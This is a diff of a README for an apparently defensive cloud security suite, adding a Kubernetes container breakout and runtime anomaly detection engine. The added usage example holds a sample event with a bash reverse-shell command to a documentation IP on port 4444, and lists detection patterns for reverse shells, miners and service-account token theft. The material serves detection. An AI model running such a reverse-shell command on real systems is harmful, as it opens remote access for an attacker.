@@ -1,6 +1,6 @@
 # Cloud Security Sentinel Suite
 
-A production-grade cloud security engineering, threat detection, and AI defense suite built for Microsoft Sentinel and multi-cloud environments. It delivers validated KQL analytic rules, multi-cloud Sigma detection signatures, CloudTrail alert patterns, a SOAR automated incident response playbook orchestrator with cryptographic rollback tokens, threat intelligence ingestion engines, **SOC7: an AI Security & LLM Guardrails framework** (OWASP LLM Top 10 & MITRE ATLAS), and the **Cloud IAM Privilege Escalation & Lateral Movement Threat Engine** for modeling attack graphs, discovering multi-hop privilege escalation vectors, and synthesizing automated least-privilege guardrails.
+A production-grade cloud security engineering, threat detection, and AI defense suite built for Microsoft Sentinel and multi-cloud environments. It delivers validated KQL analytic rules, multi-cloud Sigma detection signatures, CloudTrail alert patterns, a SOAR automated incident response playbook orchestrator with cryptographic rollback tokens, threat intelligence ingestion engines, **SOC7: an AI Security & LLM Guardrails framework** (OWASP LLM Top 10 & MITRE ATLAS), the **Cloud IAM Privilege Escalation & Lateral Movement Threat Engine** for modeling attack graphs, and the **Cloud Container & Kubernetes Workload Runtime Threat Defense Engine** for container breakout detection, runtime behavioral analysis, and automated admission guardrail synthesis.
 
 ---
 
@@ -14,6 +14,7 @@ flowchart TD
         TI_FEEDS["Threat Intel Feeds & Unstructured Reports"]
         AI_TELEMETRY["Azure OpenAI & Cognitive Telemetry"]
         IAM_POLICIES["Cloud IAM & RBAC Permission Schemas"]
+        K8S_LOGS["Kubernetes Audit Logs & Container Telemetry"]
     end
 
     subgraph IAMThreat ["2. IAM Threat Modeling & Lateral Movement"]
@@ -23,19 +24,26 @@ flowchart TD
         REMEDIATION_GEN["Automated SCP & Deny Guardrail Synthesizer"]
     end
 
-    subgraph AISec ["3. AI Security & Guardrails (SOC7)"]
+    subgraph ContainerSec ["3. Container & Workload Defense"]
+        ESCAPE_EVAL["Container Breakout & Escape Detector"]
+        RUNTIME_ANOMALY["Runtime Anomaly Engine (Reverse Shell, Miners)"]
+        K8S_AUDIT["Kubernetes Audit Log Threat Analyzer"]
+        GUARDRAIL_SYNTH["ValidatingAdmissionPolicy & OPA Synthesizer"]
+    end
+
+    subgraph AISec ["4. AI Security & Guardrails (SOC7)"]
         INJ_DEFENSE["Prompt Injection & Jailbreak Defense"]
         SECRET_SCRUB["Reversible Secret Vault & Data Scrubber"]
         TOOL_GATE["Least Privilege Tool Policy Gate"]
         SOC7_TRIAGE["Automated KQL Hunting & Triage Copilot"]
     end
 
-    subgraph Parsing ["4. Threat Intel Normalization"]
+    subgraph Parsing ["5. Threat Intel Normalization"]
         PARSER["IOC Refanger & Bogon Filter"]
         WATCHLIST["Sentinel Watchlist & API Exporter"]
     end
 
-    subgraph Detection ["5. Detection & Correlation Engine"]
+    subgraph Detection ["6. Detection & Correlation Engine"]
         KQL["Microsoft Sentinel KQL Rules"]
         SIGMA["Multi-Cloud Sigma Rules"]
         CT_RULES["CloudTrail Threat Patterns"]
@@ -43,32 +51,36 @@ flowchart TD
         TI_CORR["Sentinel TI Feed Network Correlation"]
     end
 
-    subgraph SOAR ["6. SOAR Playbook Orchestration"]
+    subgraph SOAR ["7. SOAR Playbook Orchestration"]
         TRIAGE["Incident Blast Radius Triage"]
         PLAYBOOKS["Playbook Engine (Identity, Network, Persistence)"]
         ROLLBACK["Cryptographic Rollback Ledger"]
     end
 
-    subgraph Evaluation ["7. Verification & Auditing"]
+    subgraph Evaluation ["8. Verification & Auditing"]
         CIS["Compliance Baseline Evaluator"]
-        TESTS["Automated CI Test Suite (44 Tests Passing)"]
+        TESTS["Automated CI Test Suite (57 Tests Passing)"]
     end
 
-    subgraph Response ["8. Automated Containment & Hardening"]
+    subgraph Response ["9. Automated Containment & Hardening"]
         TOKEN_REVOKE["User Session & Token Revocation"]
         QUARANTINE["Instance Network Isolation"]
         STORAGE_FIX["Storage Exposure Lockdown"]
         FIREWALL_BLOCK["Perimeter IP Drop Rules"]
         SCP_DEPLOY["Automated SCP / Deny Guardrail Deployment"]
+        ADMISSION_DEPLOY["Kubernetes Admission Policy Enforcement"]
     end
 
     IAM_POLICIES --> VECTOR_EVAL --> ATTACK_GRAPH --> BLAST_RADIUS --> REMEDIATION_GEN --> SCP_DEPLOY
+    K8S_LOGS --> ESCAPE_EVAL --> RUNTIME_ANOMALY --> K8S_AUDIT --> GUARDRAIL_SYNTH --> ADMISSION_DEPLOY
     TI_FEEDS --> PARSER --> WATCHLIST --> TI_CORR
     AI_TELEMETRY --> INJ_DEFENSE --> SECRET_SCRUB --> SOC7_TRIAGE
     AZ_LOGS --> KQL
     AZ_LOGS --> SIGMA
     AWS_LOGS --> CT_RULES
     AI_TELEMETRY --> AI_RULES
+    K8S_LOGS --> KQL
+    K8S_LOGS --> SIGMA
     KQL --> TRIAGE
     SIGMA --> TRIAGE
     CT_RULES --> TRIAGE
@@ -88,17 +100,22 @@ flowchart TD
 ```text
 cloud-security-sentinel-suite/
 ├── .github/workflows/
-│   └── ci.yml                     # Automated GitHub Actions CI pipeline (44 tests)
+│   └── ci.yml                     # Automated GitHub Actions CI pipeline (57 tests)
 ├── ai_security/                   # SOC7 AI security & LLM guardrails engine
 │   ├── __init__.py
 │   └── soc7_assistant.py          # Prompt injection, secret scrubber, tool policy & triage
 ├── compliance/
 │   └── cis_azure_benchmark_audit.py # Config audit against baseline standards
+├── container_security/            # Container breakout, runtime anomaly & K8s admission engine
+│   ├── __init__.py
+│   └── workload_defense_engine.py # Escape detector, runtime monitor, audit analyzer & policy synthesizer
 ├── detections/
 │   ├── azure/kql/                 # KQL queries mapped to MITRE ATT&CK
 │   │   ├── ai_workloads/          # Azure OpenAI prompt injection & fuzzing detection
 │   │   │   └── azure_openai_prompt_injection_spike.kql
 │   │   ├── compute/               # Run Command execution detection
+│   │   ├── containers/            # AKS privileged container & escape primitive detection
+│   │   │   └── azure_aks_privileged_container_escape.kql
 │   │   ├── identity/              # PIM elevation, RBAC custom role abuse & persistence
 │   │   │   ├── azure_ad_pim_elevation_abuse.kql
 │   │   │   └── azure_rbac_custom_role_privilege_escalation.kql
@@ -112,7 +129,8 @@ cloud-security-sentinel-suite/
 │   └── sigma/cloud/               # Multi-cloud Sigma detection rules
 │       ├── azure_cognitive_services_suspicious_activity.yml
 │       ├── azure_rbac_custom_role_privilege_escalation.yml
-│       └── azure_service_principal_credentials_added.yml
+│       ├── azure_service_principal_credentials_added.yml
+│       └── k8s_audit_cluster_admin_binding.yml
 ├── identity_threat/               # Cloud IAM privilege escalation & attack path engine
 │   ├── __init__.py
 │   └── iam_escalation_engine.py   # Multi-cloud attack graph, BFS path finder, blast radius & SCP generator
@@ -127,6 +145,7 @@ cloud-security-sentinel-suite/
 │   └── ioc_threat_enricher.py     # IOC parser, defang/refang, and Sentinel exporter
 ├── tests/
 │   ├── test_ai_security_soc7.py             # Unit tests for prompt injection, scrubbing & triage
+│   ├── test_container_workload_defense.py   # Unit tests for container escape, runtime & K8s audit
 │   ├── test_detection_syntax.py             # KQL, CloudTrail, & Sigma validation
 │   ├── test_iam_escalation_engine.py        # Unit tests for attack path traversal, blast radius & SCPs
 │   ├── test_remediation_modules.py          # Unit test suite for remediation
@@ -142,6 +161,8 @@ cloud-security-sentinel-suite/
 
 | Rule Name | Format | Platform | Target Service | Severity | MITRE ATT&CK / ATLAS |
 |---|---|---|---|---|---|
+| Azure AKS Privileged Container & Escape Primitives | KQL | Azure | AKSAudit / Containers | High | T1611, T1610 |
+| Kubernetes Audit Cluster-Admin Role Binding Grant | Sigma | Multi-Cloud | Kubernetes Audit | Critical | T1098, T1078 |
 | Azure AD PIM Elevation Abuse | KQL | Azure | Entra ID / AuditLogs | High | T1078.004, T1098.003 |
 | Service Principal Credential Addition | KQL | Azure | Entra ID / AuditLogs | High | T1098.001, T1136.003 |
 | Service Principal Credential Addition | Sigma | Azure | Entra ID / AuditLogs | High | T1098.001 |
@@ -155,6 +176,74 @@ cloud-security-sentinel-suite/
 | Microsoft Sentinel TI Network Match | KQL | Azure | ThreatIntelligence / CommonSecurityLog | High | T1071.001, T1573, T1043 |
 | Unapproved IAM Access Keys | JSON | AWS | IAM | High | T1098.001, T1078.004 |
 | S3 Wildcard Policy Modification | JSON | AWS | Amazon S3 | Critical | T1530, T1562.001 |
+
+---
+
+## Cloud Container & Kubernetes Workload Runtime Threat Defense Engine
+
+The `container_security.workload_defense_engine` module safeguards cloud-native workloads across Azure AKS, AWS EKS, Google GKE, and on-premises Kubernetes against container breakout, runtime process hijacking, and cluster-level privilege escalation:
+
+- **Static Workload Breakout Evaluation (`ContainerEscapeDetector`)**:
+  - Detects container breakout configurations: `privileged: true`, host root mounts (`hostPath: /`), and daemon socket mounts (`/var/run/docker.sock`, `containerd.sock`).
+  - Flags dangerous kernel capabilities (`CAP_SYS_ADMIN`, `CAP_SYS_RAWIO`, `CAP_SYS_PTRACE`, `CAP_NET_ADMIN`).
+  - Identifies host namespace compromises: `hostPID: true`, `hostNetwork: true`, `hostIPC: true`.
+  - Evaluates Pod Security Standards (PSS) alignment: classifies workloads as `Privileged`, `Baseline`, or `Restricted`.
+- **Runtime Behavioral Anomaly Engine (`RuntimeAnomalyDetector`)**:
+  - Traps interactive reverse shells spawned in containers (bash socket redirection, python pty, netcat/socat `-e`).
+  - Identifies unauthorized cryptocurrency miners (`xmrig`, `minerd`, `stratum+tcp` protocols).
+  - Flags anomalous binary executions from volatile and memory-backed directories (`/dev/shm`, `/tmp`, `/var/tmp`).
+  - Traps internal credential harvesting targeting `/var/run/secrets/kubernetes.io/serviceaccount/token`.
+- **Kubernetes Audit Threat Modeler (`KubernetesAuditAnalyzer`)**:
+  - Inspects Kubernetes API audit logs for unauthorized `ClusterRoleBinding` grants to `cluster-admin`.
+  - Flags bulk secret enumeration across production namespaces.
+  - Monitors high-frequency interactive `pods/exec` sessions.
+- **Automated Admission Guardrail Synthesizer (`AdmissionGuardrailSynthesizer`)**:
+  - Generates native Kubernetes 1.28+ `ValidatingAdmissionPolicy` and `ValidatingAdmissionPolicyBinding` using Common Expression Language (CEL).
+  - Synthesizes OPA Gatekeeper `ConstraintTemplate` and `Constraint` (Rego).
+  - Synthesizes Kyverno `ClusterPolicy` definitions.
+
+```python
+from container_security import (
+    WorkloadDefenseEngine,
+    ThreatSeverity,
+)
+
+# 1. Initialize engine
+engine = WorkloadDefenseEngine()
+
+# 2. Assess Kubernetes Pod specification for breakout vectors
+pod_spec = {
+    "apiVersion": "v1",
+    "kind": "Pod",
+    "metadata": {"name": "collector-agent", "namespace": "prod"},
+    "spec": {
+        "hostPID": True,
+        "volumes": [{"name": "sock", "hostPath": {"path": "/var/run/docker.sock"}}],
+        "containers": [{"name": "collector", "image": "collector:latest"}]
+    }
+}
+profile = engine.assess_workload_specification(pod_spec)
+print(f"Workload Risk: {profile.risk_score} | Level: {profile.risk_level} | PSS: {profile.pod_security_standard}")
+for finding in profile.findings:
+    print(f"  [{finding.severity.value}] {finding.title} (MITRE {finding.mitre_attack_id})")
+
+# 3. Analyze runtime telemetry event
+runtime_event = {
+    "event_type": "process",
+    "cmdline": "bash -i >& /dev/tcp/198.51.100.20/4444 0>&1",
+    "binary_path": "/bin/bash",
+    "container_id": "c-9921",
+    "pod_name": "web-frontend",
+    "namespace": "prod"
+}
+findings = engine.analyze_runtime_telemetry([runtime_event])
+if findings:
+    print(f"Runtime Alert: {findings[0].title} | Action: {findings[0].remediation_guidance}")
+
+# 4. Synthesize native Kubernetes ValidatingAdmissionPolicy guardrail
+k8s_policy = engine.synthesize_remediation_guardrails("validating_admission_policy")
+print(k8s_policy)
+```
 
 ---
 
@@ -325,4 +414,4 @@ Execute the test suite locally using standard Python:
 python3 -m unittest discover -s tests -v
 ```
 
-All 44 test cases (detection rules, Sigma signatures, IAM privilege escalation models, threat intelligence modules, SOAR playbooks, remediation modules, and SOC7 AI guardrails) are automatically validated on every push via GitHub Actions.
+All 57 test cases (detection rules, Sigma signatures, container workload defense, IAM privilege escalation models, threat intelligence modules, SOAR playbooks, remediation modules, and SOC7 AI guardrails) are automatically validated on every push via GitHub Actions.
